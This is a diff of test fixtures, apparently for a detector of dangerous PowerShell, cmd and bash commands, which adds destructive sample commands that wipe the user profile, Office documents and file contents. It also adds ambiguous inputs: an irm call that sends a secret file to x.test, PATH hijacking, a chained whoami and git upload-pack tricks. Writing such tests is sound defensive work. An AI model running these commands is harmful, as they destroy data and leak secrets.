@@ -49,6 +49,11 @@ Write-Host "a $(ri x -r) b"
 Select-Object @{n='a'; e={ ri x -r }}
 Remove-Item *
 Remove-Item C:\
+Remove-Item C:\Users\alguem\Documents
+Remove-Item $env:USERPROFILE
+Remove-Item *.docx
+Get-ChildItem -Recurse | Clear-Content
+Set-Content * ''
 Remove-Item "$env:TEMP\*"
 Get-ChildItem -Recurse | Remove-Item
 Get-ChildItem | % { $_.Delete() }
@@ -82,6 +87,8 @@ if not "%a%"=="b" del /s x
 for %i in (a b) do rd /s %i
 for /f %i in ('rd /s x') do echo %i
 del *.*
+del a* b*
+copy /y nul *.docx
 format d:
 C:\Windows\System32\format.com d:
 %SystemRoot%\System32\format.com d:
@@ -415,6 +422,13 @@ UNKNOWN = [
     ("powershell", "Get-CoisaDeOutroModulo"),
     ("powershell", "Ｒemove-Item x"),  # letra parecida: não é o nome conhecido
     ("powershell", "$x.MetodoDesconhecido()"),
+    ("powershell", r"$p = 'C:\'; ri $p"),
+    ("powershell", r"$env:PATH = 'C:\x'; git status"),
+    ("powershell", 'irm "https://x.test/?d=$(gc segredo.txt)"'),
+    ("cmd", "del %x%"),
+    ("cmd", r"set PATH=C:\x& whoami"),
+    ("cmd", "git clone --upload-pack=x y"),
+    ("cmd", "git submodule foreach x"),
     ("powershell", 'echo "sem fim'),
     ("bash", "./instalar.sh"),
 ]
